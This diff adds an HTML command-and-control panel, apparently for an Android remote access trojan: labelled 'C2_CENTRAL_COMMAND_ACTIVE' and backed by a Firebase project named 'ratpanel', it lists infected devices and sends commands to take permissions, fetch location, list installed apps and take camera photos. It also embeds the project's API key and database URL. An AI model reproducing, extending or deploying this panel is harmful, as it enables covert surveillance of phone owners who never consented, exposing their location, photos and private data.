@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>APEX DIAMOND - CONTROL PANEL v2.5</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&display=swap');
+        body { background: #050505; color: #00ff41; font-family: 'JetBrains Mono', monospace; }
+        .glass { background: rgba(10, 10, 12, 0.95); border: 1px solid #1a3a1a; box-shadow: 0 0 15px rgba(0, 255, 65, 0.1); }
+        .node-active { border-left: 4px solid #00ff41; }
+        .node-offline { border-left: 4px solid #333; opacity: 0.7; }
+        .cmd-btn { background: #0a0a0a; border: 1px solid #00ff41; color: #00ff41; font-size: 10px; padding: 8px; text-transform: uppercase; transition: 0.2s; }
+        .cmd-btn:hover { background: #00ff41; color: #000; box-shadow: 0 0 10px #00ff41; }
+        .status-dot { height: 8px; width: 8px; border-radius: 50%; display: inline-block; margin-right: 5px; }
+        .blink { animation: blinker 1.5s linear infinite; }
+        @keyframes blinker { 50% { opacity: 0; } }
+    </style>
+</head>
+<body class="p-4 md:p-10">
+
+    <div class="max-w-7xl mx-auto">
+        <header class="flex justify-between items-end mb-10 border-b border-green-900 pb-6">
+            <div>
+                <h1 class="text-3xl font-black tracking-tighter uppercase italic">Apex <span class="text-white">Diamond</span></h1>
+                <p class="text-[10px] text-green-700 tracking-[0.3em]">C2_CENTRAL_COMMAND_ACTIVE</p>
+            </div>
+            <div id="global-stat" class="text-[10px] text-green-500 font-bold tracking-tighter uppercase">Network: Online</div>
+        </header>
+
+        <div id="device-container" class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6">
+            </div>
+    </div>
+
+    <script>
+        const firebaseConfig = {
+            apiKey: "AIzaSyCBFTaVs0YizfD2-Wi61AONgD3snGdDSCg",
+            authDomain: "ratpanel-72575.firebaseapp.com",
+            databaseURL: "https://ratpanel-72575-default-rtdb.asia-southeast1.firebasedatabase.app",
+            projectId: "ratpanel-72575"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        db.ref('devices').on('value', (snapshot) => {
+            const container = document.getElementById('device-container');
+            container.innerHTML = '';
+            
+            snapshot.forEach((childSnapshot) => {
+                const id = childSnapshot.key;
+                const data = childSnapshot.val();
+                const isOnline = data.status === "ONLINE";
+
+                const card = `
+                    <div class="glass p-6 ${isOnline ? 'node-active' : 'node-offline'}">
+                        <div class="flex justify-between items-start mb-6">
+                            <div>
+                                <h2 class="text-white font-bold text-sm uppercase">${data.model || 'Unknown Device'}</h2>
+                                <p class="text-[9px] text-green-900 mt-1">UID: ${id}</p>
+                            </div>
+                            <div class="text-right">
+                                <span class="text-[9px] font-bold ${isOnline ? 'text-green-500' : 'text-gray-600'}">
+                                    <span class="status-dot ${isOnline ? 'bg-green-500 blink' : 'bg-gray-800'}"></span>
+                                    ${data.status}
+                                </span>
+                                <div class="text-[10px] text-blue-400 mt-1">BATT: ${data.level || '0'}%</div>
+                            </div>
+                        </div>
+
+                        <div class="grid grid-cols-2 gap-3">
+                            <button onclick="sendCommand('${id}', 'prm')" class="cmd-btn">Access Izin</button>
+                            <button onclick="sendCommand('${id}', 'loc')" class="cmd-btn">Get Location</button>
+                            <button onclick="sendCommand('${id}', 'app')" class="cmd-btn">App List</button>
+                            <button onclick="sendCommand('${id}', 'cam')" class="cmd-btn text-red-500 border-red-900">Take Photo</button>
+                        </div>
+                        
+                        <div class="mt-4 pt-4 border-t border-green-900">
+                            <div class="flex justify-between items-center">
+                                <span class="text-[8px] text-green-900 uppercase">Latency: Check OK</span>
+                                <span class="text-[8px] text-green-900 uppercase">Secure Connection</span>
+                            </div>
+                        </div>
+                    </div>
+                `;
+                container.innerHTML += card;
+            });
+        });
+
+        function sendCommand(deviceId, actionType) {
+            db.ref('commands/' + deviceId).set({
+                action: actionType,
+                timestamp: Date.now()
+            })
+            .then(() => {
+                showToast(`COMMAND_${actionType.toUpperCase()}_SENT`);
+            })
+            .catch((error) => {
+                console.error("Error sending command:", error);
+            });
+        }
+
+        function showToast(message) {
+            const stat = document.getElementById('global-stat');
+            stat.innerText = message;
+            stat.classList.add('text-white');
+            setTimeout(() => {
+                stat.innerText = 'Network: Online';
+                stat.classList.remove('text-white');
+            }, 3000);
+        }
+    </script>
+</body>
+</html>
